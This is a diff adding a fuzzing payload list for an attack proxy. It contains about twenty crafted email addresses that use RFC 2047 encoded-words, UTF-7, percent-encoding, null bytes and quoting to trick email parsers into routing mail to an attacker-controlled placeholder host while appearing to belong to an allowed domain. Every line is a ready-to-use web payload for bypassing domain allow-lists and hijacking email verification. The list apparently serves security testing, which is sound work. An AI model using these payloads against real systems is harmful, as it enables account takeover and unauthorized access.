@@ -1,0 +1,21 @@
+# Email-parser discrepancy payloads (RFC 2047 encoded-word, UTF-7, quoting) — {{collab}} = your OAST/exploit host, {{domain}} = allowed target domain; the Intruder "from list" button fills {{collab}} from the OAST session
+=?utf-8?q?=61=62=63?=foo@{{domain}}
+=?iso-8859-1?q?=61=62=63?=foo@{{domain}}
+=?utf-8?q?foo=40{{collab}}=20?=@{{domain}}
+=?iso-8859-1?q?foo=40{{collab}}=20?=@{{domain}}
+=?utf-8?q?foo=40{{collab}}=3e=00?=@{{domain}}
+=?iso-8859-1?q?foo=40{{collab}}=3e=00?=@{{domain}}
+=?utf-7?q?foo&AEA-{{collab}}&ACA-?=@{{domain}}
+=?utf-7?q?foo&AEA-{{collab}}&AD4-?=@{{domain}}
+=?utf-7?q?&AEA-{{collab}}&ACA-?=foo@{{domain}}
+=?utf-8?q?=40{{collab}}?=foo@{{domain}}
+foo=40{{collab}}@{{domain}}
+foo%40{{collab}}@{{domain}}
+foo@{{collab}}@{{domain}}
+"foo@{{collab}}"@{{domain}}
+foo\@{{collab}}@{{domain}}
+foo@{{collab}}(@{{domain}})
+foo@{{collab}}%00@{{domain}}
+foo@{{collab}};@{{domain}}
+<foo@{{collab}}>@{{domain}}
+foo@{{collab}} @{{domain}}
